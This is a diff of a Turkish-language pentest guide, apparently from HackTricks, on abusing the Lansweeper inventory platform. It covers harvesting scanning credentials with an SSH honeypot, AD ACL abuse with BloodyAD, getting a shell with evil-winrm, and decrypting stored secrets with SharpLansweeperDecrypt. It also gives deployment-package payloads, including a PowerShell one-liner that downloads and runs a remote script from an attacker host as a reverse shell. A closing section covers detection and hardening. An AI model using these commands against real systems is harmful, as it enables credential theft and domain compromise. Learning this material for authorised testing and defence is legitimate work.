@@ -1,34 +1,35 @@
-# Lansweeper Abuse: Credential Harvesting, Secrets Decryption ve Deployment RCE
+# <span class="translation-source-anchor" id="lansweeper-abuse-credential-harvesting-secrets-decryption-and-deployment-rce"></span>Lansweeper’ın Kötüye Kullanımı: Kimlik Bilgisi Toplama, Gizli Bilgilerin Şifresini Çözme ve Dağıtım Üzerinden RCE
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Lansweeper, genellikle Windows üzerinde dağıtılan ve Active Directory ile entegre edilen bir IT asset discovery ve inventory platformudur. Lansweeper'da yapılandırılan credentials, scanning engine'leri tarafından SSH, SMB/WMI ve WinRM gibi protokoller üzerinden asset'lere authenticate olmak için kullanılır. Yanlış yapılandırmalar sıklıkla şunlara olanak tanır:
+Lansweeper, genellikle Windows üzerinde dağıtılan ve Active Directory ile tümleşik çalışan bir BT varlık keşif ve envanter platformudur. Lansweeper’da yapılandırılan kimlik bilgileri, tarama motorlarının SSH, SMB/WMI ve WinRM gibi protokoller üzerinden varlıklarda kimlik doğrulaması yapmasını sağlar. Hatalı yapılandırmalar sıklıkla şunlara olanak tanır:
 
-- Bir scanning target'ı attacker-controlled bir host'a (honeypot) yönlendirerek credential interception
-- Lansweeper ile ilişkili gruplar tarafından açığa çıkarılan AD ACL'lerini abuse ederek remote access elde etme
-- Lansweeper'da yapılandırılmış secret'ların (connection string'ler ve stored scanning credentials) on-host decryption işlemi
-- Deployment özelliği üzerinden managed endpoint'lerde code execution (çoğunlukla SYSTEM olarak çalışır)
+- Bir tarama hedefini saldırganın denetimindeki bir ana bilgisayara (honeypot) yönlendirerek kimlik bilgilerinin ele geçirilmesi
+- Uzaktan erişim sağlamak için Lansweeper ile ilişkili grupların açığa çıkardığı AD ACL’lerinin kötüye kullanılması
+- Lansweeper’da yapılandırılmış gizli bilgilerin ana bilgisayarda şifresinin çözülmesi (bağlantı dizeleri ve kayıtlı tarama kimlik bilgileri)
+- Dağıtım özelliği aracılığıyla yönetilen uç noktalarda kod yürütülmesi (çoğunlukla SYSTEM olarak)
 
-Bu sayfa, engagement'lar sırasında bu davranışları abuse etmek için kullanılan pratik attacker workflow'larını ve command'lerini özetler.
+Bu sayfada, etkileşimler sırasında bu davranışları kötüye kullanmaya yönelik pratik saldırgan iş akışları ve komutlar özetlenmektedir.
 
-## 1) Honeypot ile scanning credentials harvest etme (SSH örneği)
+## <span class="translation-source-anchor" id="1-harvest-scanning-credentials-via-honeypot-ssh-example"></span>1) Honeypot aracılığıyla tarama kimlik bilgilerini toplama (SSH örneği)
 
-Fikir: host'unuzu işaret eden bir Scanning Target oluşturun ve mevcut Scanning Credentials'ları bu target'a map edin. Scan çalıştığında Lansweeper bu credentials ile authenticate olmaya çalışır ve honeypot'unuz bunları capture eder.<sup>[[1]](#references)</sup>
+Fikir: Ana bilgisayarınızı işaret eden bir Tarama Hedefi oluşturun ve mevcut Tarama Kimlik Bilgilerini bu hedefe eşleyin. Tarama çalıştığında Lansweeper bu kimlik bilgileriyle kimlik doğrulamayı deneyecek ve honeypot’unuz bunları yakalayacaktır.<sup>[[1]](#references)</sup>
 
-Adımların özeti (web UI):
-- Scanning → Scanning Targets → Add Scanning Target
-- Type: IP Range (veya Single IP) = VPN IP'niz
-- SSH port'unu erişilebilir bir değere yapılandırın (ör. 22 engelliyse 2022)
-- Schedule'ı devre dışı bırakın ve manuel olarak trigger etmeyi planlayın
-- Scanning → Scanning Credentials → Linux/SSH creds'lerin mevcut olduğundan emin olun; bunları yeni target'a map edin (gerektiğinde tümünü enable edin)
-- Target üzerinde “Scan now” seçeneğine tıklayın
-- Bir SSH honeypot çalıştırın ve denenen username/password bilgisini alın
+Adımların özeti (web arayüzü):
+- Tarama → Tarama Hedefleri → Tarama Hedefi Ekle
+  - Tür: IP Aralığı (veya Tek IP) = VPN IP’niz
+  - SSH bağlantı noktasını erişilebilir bir değere ayarlayın (ör. 22 engelliyse 2022)
+  - Zamanlamayı devre dışı bırakın ve taramayı elle başlatmayı planlayın
+- Tarama → Tarama Kimlik Bilgileri → Linux/SSH kimlik bilgilerinin mevcut olduğundan emin olun; bunları yeni hedefle eşleyin (gerektiğinde tümünü etkinleştirin)
+- Hedefte “Şimdi tara” seçeneğine tıklayın
+- Bir SSH honeypot’u çalıştırın ve denenen kullanıcı adı/parolayı alın
 
 sshesame ile örnek:<sup>[[2]](#references)</sup>
+
 ```yaml
 # sshesame.yaml
 server:
-listen_address: 0.0.0.0:2022
+  listen_address: 0.0.0.0:2022
 ```
 
 ```bash
@@ -37,32 +38,36 @@ sshesame -config sshesame.yaml
 
 # Or run the maintained container image
 docker run --rm -it -p 2022:2022 \
--v "$PWD/sshesame.yaml:/config.yaml:ro" ghcr.io/jaksi/sshesame
+  -v "$PWD/sshesame.yaml:/config.yaml:ro" ghcr.io/jaksi/sshesame
 # Expect client banner similar to RebexSSH and cleartext creds
 # authentication for user "svc_inventory_lnx" with password "<password>" accepted
 # connection with client version "SSH-2.0-RebexSSH_5.0.x" established
 ```
-Yakalanan kimlik bilgilerini DC hizmetlerine karşı doğrula:
+
+Yakalanan kimlik bilgilerini DC hizmetlerinde doğrulayın:
+
 ```bash
 # SMB/LDAP/WinRM checks (NetExec)
 netexec smb   inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 netexec ldap  inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 netexec winrm inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 ```
+
 Notlar
-- Diğer protokoller eşdeğer değildir: bir SMB/WinRM listener'ı normalde cleartext password yerine bir NTLM challenge-response elde eder. Bunu crack etmek veya relay etmek, üzerinde anlaşılan protokol korumalarına bağlıdır; bkz. [network poisoning and relay attacks](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md). SSH password authentication genellikle en basit cleartext durumudur.
-- SSH public-key authentication, username ve public-key fingerprint bilgisini sunucuya açığa çıkarır; **private key'i veya passphrase'ini değil**. Key-backed credentials bilgisini bir honeypot'un açığa çıkarmasını beklemek yerine, ele geçirilmiş Lansweeper sunucusundan kurtarın.<sup>[[2]](#references)</sup>
-- Birçok scanner kendisini farklı client banner'larıyla (ör. RebexSSH) tanıtır ve benign komutları (uname, whoami vb.) çalıştırmayı dener.
+- Diğer protokoller aynı sonucu vermez: SMB/WinRM dinleyicisi genellikle açık metin parola yerine bir NTLM sorgulama-yanıtı alır. Bunun kırılması veya aktarılması, üzerinde anlaşmaya varılan protokol korumalarına bağlıdır; bkz. [ağ zehirleme ve aktarma saldırıları](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md). SSH parola kimlik doğrulaması genellikle açık metin elde etmenin en basit yoludur.
+- SSH açık anahtarlı kimlik doğrulaması kullanıcı adını ve açık anahtar parmak izini sunucuya gösterir; ancak özel anahtarı veya onun parolasını **göstermez** . Bir honeypot’un bunları açığa çıkarmasını beklemek yerine, anahtara bağlı kimlik bilgilerini ele geçirilmiş Lansweeper sunucusundan alın.<sup>[[2]](#references)</sup>
+- Birçok tarayıcı kendilerini farklı istemci başlıklarıyla (örn. RebexSSH) tanıtır ve zararsız komutları (uname, whoami vb.) çalıştırmayı dener.
 
-### Credential selection order önemlidir
+### <span class="translation-source-anchor" id="credential-selection-order-matters"></span>Kimlik bilgilerini seçme sırası önemlidir
 
-Bir rescan için Lansweeper önce ilgili asset için en son başarılı olan credential'ı, ardından yapılandırılmış sıralarındaki açıkça eşlenmiş credential'ları ve son olarak aynı türdeki global credential'ı yeniden dener. İlk password authentication denemesini kabul eden bir honeypot bu nedenle normalde sonraki fallback credential'larını gözlemleyemez; yetkili bir credential-path assessment sırasında amaç tüm fallback sequence'i doğrulamaksa denemeleri loglayın ve reddedin.<sup>[[6]](#references)</sup>
+Yeniden taramada Lansweeper önce ilgili varlık için en son başarılı olan kimlik bilgisini, ardından açıkça eşlenen kimlik bilgilerini yapılandırıldıkları sırayla ve son olarak da aynı türdeki genel kimlik bilgisini yeniden dener. Bu nedenle, ilk parola kimlik doğrulamasını kabul eden bir honeypot genellikle sonraki yedek kimlik bilgilerini gözlemleyemez; yetkili bir kimlik bilgisi yolu değerlendirmesi sırasında amaç yedekleme sırasının tamamını doğrulamaksa girişimleri kaydedin ve reddedin.<sup>[[6]](#references)</sup>
 
-## 2) AD ACL abuse: kendinizi bir app-admin grubuna ekleyerek remote access elde etme
+## <span class="translation-source-anchor" id="2-ad-acl-abuse-gain-remote-access-by-adding-yourself-to-an-app-admin-group"></span>2) AD ACL kötüye kullanımı: kendinizi bir uygulama yöneticileri grubuna ekleyerek uzaktan erişim elde edin
 
-Ele geçirilmiş account'tan effective rights bilgisini enumerate etmek için BloodHound kullanın. Yaygın bir bulgu, scanner'a veya app'e özgü bir grubun (ör. “Lansweeper Discovery”) privileged bir grup (ör. “Lansweeper Admins”) üzerinde GenericAll hakkına sahip olmasıdır. Privileged grup aynı zamanda “Remote Management Users” grubunun üyesiyse, kendimizi eklediğimizde WinRM kullanılabilir hale gelir.<sup>[[1]](#references)[[5]](#references)</sup>
+Ele geçirilmiş hesaptan etkin izinleri numaralandırmak için BloodHound kullanın. Yaygın bir bulgu, ayrıcalıklı bir grup (örn. “Lansweeper Admins”) üzerinde GenericAll yetkisine sahip, tarayıcıya veya uygulamaya özgü bir gruptur (örn. “Lansweeper Discovery”). Ayrıcalıklı grup aynı zamanda “Remote Management Users” grubunun da üyesiyse, kendimizi eklediğimizde WinRM kullanılabilir hâle gelir.<sup>[[1]](#references)[[5]](#references)</sup>
 
-Collection örnekleri:
+Koleksiyon örnekleri:
+
 ```bash
 # NetExec collection with LDAP
 netexec ldap inventory.sweep.vl -u svc_inventory_lnx -p '<password>' --bloodhound -c All --dns-server <DC_IP>
@@ -70,64 +75,78 @@ netexec ldap inventory.sweep.vl -u svc_inventory_lnx -p '<password>' --bloodhoun
 # RustHound-CE collection (zip for BH CE import)
 rusthound-ce --domain sweep.vl -u svc_inventory_lnx -p '<password>' -c All --zip
 ```
-BloodyAD ile grup üzerinde GenericAll Exploit'i (Linux):<sup>[[4]](#references)</sup>
+
+BloodyAD ile bir grup üzerindeki GenericAll yetkisini kullanın (Linux):<sup>[[4]](#references)</sup>
+
 ```bash
 # Add our user into the target group
 bloodyAD --host inventory.sweep.vl -d sweep.vl -u svc_inventory_lnx -p '<password>' \
-add groupMember "Lansweeper Admins" svc_inventory_lnx
+  add groupMember "Lansweeper Admins" svc_inventory_lnx
 
 # Confirm WinRM access if the group grants it
 netexec winrm inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 ```
-Ardından etkileşimli bir shell elde edin:
+
+Ardından etkileşimli bir kabuk edinin:
+
 ```bash
 evil-winrm -i inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 ```
-İpucu: Kerberos işlemleri zamana duyarlıdır. KRB_AP_ERR_SKEW hatasıyla karşılaşırsanız önce DC ile senkronize olun:
+
+İpucu: Kerberos işlemleri zamana duyarlıdır. KRB_AP_ERR_SKEW hatasıyla karşılaşırsanız önce DC ile saat eşitlemesi yapın:
+
 ```bash
 sudo ntpdate <dc-fqdn-or-ip>   # or rdate -n <dc-ip>
 ```
-## 3) Host üzerindeki Lansweeper-configured secret'ların şifresini çözme
 
-Lansweeper sunucusunda ASP.NET site'ı genellikle uygulama tarafından kullanılan şifrelenmiş bir connection string ve simetrik anahtar depolar. Uygun yerel erişimle DB connection string'in şifresini çözebilir ve ardından depolanmış scanning kimlik bilgilerini çıkarabilirsiniz.<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="3-decrypt-lansweeper-configured-secrets-on-the-host"></span>3) Lansweeper tarafından yapılandırılmış sırların ana makinede şifresini çözün
+
+Lansweeper sunucusunda ASP.NET sitesi genellikle şifrelenmiş bir bağlantı dizesi ve uygulamanın kullandığı simetrik bir anahtar depolar. Uygun yerel erişiminiz varsa DB bağlantı dizesinin şifresini çözebilir ve ardından kayıtlı tarama kimlik bilgilerini çıkarabilirsiniz.<sup>[[1]](#references)</sup>
 
 Tipik konumlar:
-- Web config: `C:\Program Files (x86)\Lansweeper\Website\web.config`
-- `<connectionStrings configProtectionProvider="DataProtectionConfigurationProvider">` … `<EncryptedData>…`
-- Application key: `C:\Program Files (x86)\Lansweeper\Key\Encryption.txt`
+- Web yapılandırması: `C:\Program Files (x86)\Lansweeper\Website\web.config`
+  - `<connectionStrings configProtectionProvider="DataProtectionConfigurationProvider">` … `<EncryptedData>…`
+- Uygulama anahtarı: `C:\Program Files (x86)\Lansweeper\Key\Encryption.txt`
 
-Depolanmış creds'lerin şifresini çözme ve dökümünü alma işlemini otomatikleştirmek için SharpLansweeperDecrypt kullanın. Argüman olmadan mevcut executable `web.config` dosyasının şifresini çözer, database'e bağlanır ve yapılandırılmış tüm scanning kimlik bilgilerini döker; `-e`, şifrelenmiş bir değer ve key file zaten mevcut olduğunda offline/manual decryption işlemini de destekler:<sup>[[3]](#references)</sup>
+Kayıtlı kimlik bilgilerinin şifresini çözme ve dökümünü alma işlemlerini otomatikleştirmek için SharpLansweeperDecrypt kullanın. Argümansız çalıştırıldığında mevcut yürütülebilir dosya `web.config` dosyasının şifresini çözer, veritabanına bağlanır ve yapılandırılmış tüm tarama kimlik bilgilerinin dökümünü alır; şifrelenmiş bir değer ve anahtar dosyası zaten elinizdeyse `-e` çevrimdışı/elle şifre çözmeyi de destekler:<sup>[[3]](#references)</sup>
+
 ```powershell
 # Automatic: use the default web.config and Encryption.txt locations
 .\SharpLansweeperDecrypt.exe
 
 # Manual: decrypt one database value with an explicit key file
 .\SharpLansweeperDecrypt.exe -e '<encrypted-base64-value>' `
--p 'C:\Program Files (x86)\Lansweeper\Key\Encryption.txt'
+  -p 'C:\Program Files (x86)\Lansweeper\Key\Encryption.txt'
 
 # The repository also provides LansweeperDecrypt.ps1 when loading .NET tooling is unsuitable
 powershell -ExecutionPolicy Bypass -File .\LansweeperDecrypt.ps1
 ```
-Beklenen çıktı, DB bağlantı ayrıntılarını ve ortam genelinde kullanılan Windows ve Linux hesapları gibi düz metin tarama kimlik bilgilerini içerir. Bunlar genellikle domain host'larında yükseltilmiş yerel yetkilere sahiptir:
+
+Beklenen çıktı; DB bağlantı ayrıntılarını ve kuruluş genelinde kullanılan Windows ve Linux hesapları gibi şifresi açık tarama kimlik bilgilerini içerir. Bunlar genellikle etki alanı ana makinelerinde yükseltilmiş yerel ayrıcalıklara sahiptir:
+
 ```text
 Inventory Windows  SWEEP\svc_inventory_win  <StrongPassword!>
 Inventory Linux    svc_inventory_lnx        <StrongPassword!>
 ```
-Ayrıcalıklı erişim için kurtarılmış Windows tarama kimlik bilgilerini kullanın:
+
+Ayrıcalıklı erişim için kurtarılan Windows tarama kimlik bilgilerini kullanın:
+
 ```bash
 netexec winrm inventory.sweep.vl -u svc_inventory_win -p '<StrongPassword!>'
 # Typically local admin on the Lansweeper-managed host; often Administrators on DCs/servers
 ```
-## 4) Lansweeper Deployment → SYSTEM RCE
 
-“Lansweeper Admins” üyesi olarak web arayüzü, Deployment ve Configuration bölümlerini kullanıma açar. Deployment → Deployment packages altında, hedeflenen asset'lerde arbitrary commands çalıştıran paketler oluşturabilirsiniz. Lansweeper, hedefin Task Scheduler ve `C$` öğelerine erişmek için yönetici tarama kimlik bilgilerini kullanır ve ardından deployment için bir task oluşturur. Paket **System Account** run mode'unu kullandığında payload `NT AUTHORITY\SYSTEM` olarak çalışır; diğer run mode'ları eşlenen tarama kimliğini veya o anda oturum açmış kullanıcıyı kullanabilir. Bu nedenle SYSTEM varsayımı yapmak yerine seçili modu doğrulayın.<sup>[[1]](#references)[[7]](#references)</sup>
+## <span class="translation-source-anchor" id="4-lansweeper-deployment--system-rce"></span>4) Lansweeper Deployment → SYSTEM düzeyinde uzaktan kod yürütme
 
-High-level steps:
-- PowerShell veya cmd one-liner (reverse shell, add-user vb.) çalıştıran yeni bir Deployment package oluşturun.
-- İstenen asset'i (ör. Lansweeper'ın çalıştığı DC/host) hedefleyin ve Deploy/Run now'a tıklayın.
-- Shell'inizi SYSTEM olarak yakalayın.
+“Lansweeper Admins” üyesi olarak web arayüzünde Deployment ve Configuration bölümleri görünür. Deployment → Deployment packages bölümünde, hedeflenen varlıklarda rastgele komutlar çalıştıran paketler oluşturabilirsiniz. Lansweeper, hedefin Görev Zamanlayıcısı'na ve `C$`'a erişmek için yönetici tarama kimlik bilgilerini kullanır, ardından dağıtım için bir görev oluşturur. Paket **System Account** çalıştırma modunu kullanıyorsa yük `NT AUTHORITY\SYSTEM` olarak çalıştırılır; diğer çalıştırma modlarında eşlenen tarama kimlik bilgileri veya o anda oturum açmış kullanıcı kullanılabilir, bu nedenle SYSTEM olduğunu varsaymak yerine seçili modu doğrulayın.<sup>[[1]](#references)[[7]](#references)</sup>
 
-Example payloads (PowerShell):
+Üst düzey adımlar:
+- PowerShell veya cmd tek satırlık komutu (ters kabuk, kullanıcı ekleme vb.) çalıştıran yeni bir Deployment paketi oluşturun.
+- İstenen varlığı (ör. Lansweeper'ın çalıştığı etki alanı denetleyicisini/ana bilgisayarı) hedefleyin ve Deploy/Run now'a tıklayın.
+- SYSTEM olarak kabuğunuzu yakalayın.
+
+Örnek yükler (PowerShell):
+
 ```powershell
 # Simple test
 powershell -nop -w hidden -c "whoami > C:\Windows\Temp\ls_whoami.txt"
@@ -135,36 +154,37 @@ powershell -nop -w hidden -c "whoami > C:\Windows\Temp\ls_whoami.txt"
 # Reverse shell example (adapt to your listener)
 powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://<attacker>/rs.ps1')"
 ```
+
 OPSEC
-- Deployment actions are noisy and leave logs in Lansweeper and Windows event logs. Dikkatli kullanın.
+- Dağıtım eylemleri gürültülüdür ve Lansweeper günlüklerinde ve Windows olay günlüklerinde iz bırakır. Dikkatli kullanın.
 
-### Deployment artifacts and a second credential exposure point
+### <span class="translation-source-anchor" id="deployment-artifacts-and-a-second-credential-exposure-point"></span>Dağıtım kalıntıları ve ikinci bir kimlik bilgisi ifşa noktası
 
-Tarayıcı, deployment executable dosyasını `C:\Windows\LSDeployment` altında `C$` üzerinden yazar. Package dosyaları normalde `C:\Program Files (x86)\Lansweeper\PackageShare` tarafından desteklenen `DefaultPackageShare$` üzerinden veya IP aralığına özgü bir package share üzerinden okunur. Önemli olarak Lansweeper, package-share credential bilgisinin **deployment alan her bilgisayarın registry'sinde geri döndürülebilir şekilde şifrelenmiş biçimde saklandığını** belirtir. Ele geçirilmiş bir managed endpoint'i bu share hesabı için olası bir disclosure noktası olarak değerlendirin ve Lansweeper etkinliklerini yeniden oluştururken deployment dizinini, scheduled-task geçmişini ve yapılandırılmış package share'leri inceleyin.<sup>[[7]](#references)</sup>
+Tarayıcı, dağıtım yürütülebilir dosyasını `C:\Windows\LSDeployment` altına `C$` üzerinden yazar. Paket dosyaları genellikle `DefaultPackageShare$` konumundan (bu konumun arka ucunda `C:\Program Files (x86)\Lansweeper\PackageShare` bulunur) veya IP aralığına özgü bir paket paylaşımından okunur. Önemli bir nokta: Lansweeper, paket paylaşımının kimlik bilgilerinin dağıtım alan her bilgisayarın kayıt defterinde **tersine çevrilebilir biçimde şifrelenmiş olarak saklandığını** belgeliyor. Ele geçirilmiş bir yönetilen uç noktayı bu paylaşım hesabının bilgilerinin ifşa olabileceği bir nokta olarak değerlendirin; Lansweeper etkinliğini yeniden oluştururken dağıtım dizinini, zamanlanmış görev geçmişini ve yapılandırılmış paket paylaşımlarını inceleyin.<sup>[[7]](#references)</sup>
 
-## Detection and hardening
+## <span class="translation-source-anchor" id="detection-and-hardening"></span>Tespit ve güçlendirme
 
-- Anonymous SMB enumerations işlemlerini kısıtlayın veya kaldırın. RID cycling ve Lansweeper share'lerine yönelik anormal erişimleri izleyin.
-- Egress kontrolleri: scanner host'larından dışarıya giden SSH/SMB/WinRM trafiğini engelleyin veya sıkı şekilde kısıtlayın. Standart olmayan portlar (ör. 2022) ve Rebex gibi alışılmadık client banner'ları için alert oluşturun.
-- `Website\\web.config` ve `Key\\Encryption.txt` dosyalarını koruyun. Secret'ları bir vault'a taşıyın ve exposure durumunda rotate edin. Mümkün olduğunda minimum yetkili service account'ları ve gMSA kullanmayı değerlendirin.
-- AD monitoring: Lansweeper ile ilgili gruplardaki (ör. “Lansweeper Admins”, “Remote Management Users”) değişiklikler ve privileged group'lara GenericAll/Write membership yetkisi veren ACL değişiklikleri için alert oluşturun.
-- Deployment package oluşturma/değiştirme/çalıştırma işlemlerini audit edin ve yeni remote scheduled task'leri `C:\Windows\LSDeployment` konumuna yapılan yazma işlemleriyle ilişkilendirin; `cmd.exe`/`powershell.exe` başlatan veya beklenmeyen outbound connection'lar oluşturan package'ler için alert oluşturun.
-- Package-share credential'larına yalnızca **Read & Execute** yetkisi verin ve bunları administration için asla yeniden kullanmayın. Pratik olduğunda agent-based inventory'yi tercih edin: tüm bilgisayarlar bir agent tarafından taranıyorsa ve deployment module kullanılmıyorsa Lansweeper'ın stored computer scanning credential'larına ihtiyacı yoktur.<sup>[[6]](#references)[[7]](#references)</sup>
+- Anonim SMB numaralandırmalarını kısıtlayın veya kaldırın. RID döngüsü ve Lansweeper paylaşımlarına yönelik olağandışı erişimler için izleme yapın.
+- Çıkış denetimleri: tarayıcı ana bilgisayarlarından dışarı giden SSH/SMB/WinRM trafiğini engelleyin veya sıkı biçimde kısıtlayın. Standart dışı bağlantı noktaları (ör. 2022) ve Rebex gibi alışılmadık istemci başlıkları için uyarı oluşturun.
+- `Website\\web.config` ve `Key\\Encryption.txt` dosyalarını koruyun. Gizli bilgileri bir kasaya taşıyın ve ifşa durumunda değiştirin. Mümkün olduğunda en az ayrıcalıklı hizmet hesaplarını ve gMSA'yı değerlendirin.
+- AD izleme: Lansweeper ile ilgili gruplardaki (“Lansweeper Admins”, “Remote Management Users” gibi) değişiklikler ve ayrıcalıklı gruplara GenericAll/Write üyeliği veren ACL değişiklikleri için uyarı oluşturun.
+- Deployment paketi oluşturma/değiştirme/çalıştırma işlemlerini denetleyin ve yeni uzak zamanlanmış görevleri `C:\Windows\LSDeployment` dizinine yazma işlemleriyle ilişkilendirin; `cmd.exe`/`powershell.exe` başlatan veya beklenmedik dış bağlantılar kuran paketler için uyarı oluşturun.
+- Paket paylaşımı kimlik bilgilerine yalnızca **Okuma ve Yürütme** izni verin ve bunları yönetim için asla yeniden kullanmayın. Uygulanabilir olduğunda aracı tabanlı envanteri tercih edin: tüm bilgisayarlar bir aracı tarafından taranıyorsa ve dağıtım modülü kullanılmıyorsa, Lansweeper'ın saklanan bilgisayar tarama kimlik bilgilerine ihtiyacı yoktur.<sup>[[6]](#references)[[7]](#references)</sup>
 
-## Related topics
-- [SMB/LSA/SAMR enumeration and RID cycling](../../network-services-pentesting/pentesting-smb/rpcclient-enumeration.md)
-- [Kerberos authentication and clock-skew considerations](kerberos-authentication.md)
-- [BloodHound path analysis](bloodhound.md)
-- [WinRM usage and lateral movement](../lateral-movement/winrm.md)
+## <span class="translation-source-anchor" id="related-topics"></span>İlgili konular
+- [SMB/LSA/SAMR numaralandırması ve RID döngüsü](../../network-services-pentesting/pentesting-smb/rpcclient-enumeration.md)
+- [Kerberos kimlik doğrulaması ve saat farkı değerlendirmeleri](kerberos-authentication.md)
+- [BloodHound yol analizi](bloodhound.md)
+- [WinRM kullanımı ve yanal hareket](../lateral-movement/winrm.md)
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
-- [1] [HTB: Sweep — Lansweeper Scanning, AD ACLs ve Secrets'ı Kötüye Kullanarak DC'yi Ele Geçirme (0xdf)](https://0xdf.gitlab.io/2025/08/14/htb-sweep.html)
-- [2] [sshesame (SSH honeypot'u)](https://github.com/jaksi/sshesame)
+- [1] [HTB: Sweep — Lansweeper taramasını, AD ACL'lerini ve sırları kötüye kullanarak DC'yi ele geçirme (0xdf)](https://0xdf.gitlab.io/2025/08/14/htb-sweep.html)
+- [2] [sshesame (SSH tuzak sunucusu)](https://github.com/jaksi/sshesame)
 - [3] [SharpLansweeperDecrypt](https://github.com/Yeeb1/SharpLansweeperDecrypt)
 - [4] [BloodyAD](https://github.com/CravateRouge/bloodyAD)
 - [5] [BloodHound CE](https://github.com/SpecterOps/BloodHound)
-- [6] [Scanning credential'ları oluşturma ve eşleme — Lansweeper Classic](https://docs.lansweeper.com/classic/docs/create-and-map-scanning-credentials)
-- [7] [Deployment gereksinimleri — Lansweeper Classic](https://docs.lansweeper.com/classic/docs/deployment-requirements)
+- [6] [Tarama kimlik bilgilerini oluşturma ve eşleme — Lansweeper Classic](https://docs.lansweeper.com/classic/docs/create-and-map-scanning-credentials)
+- [7] [Dağıtım gereksinimleri — Lansweeper Classic](https://docs.lansweeper.com/classic/docs/deployment-requirements)
 {{#include ../../banners/hacktricks-training.md}}
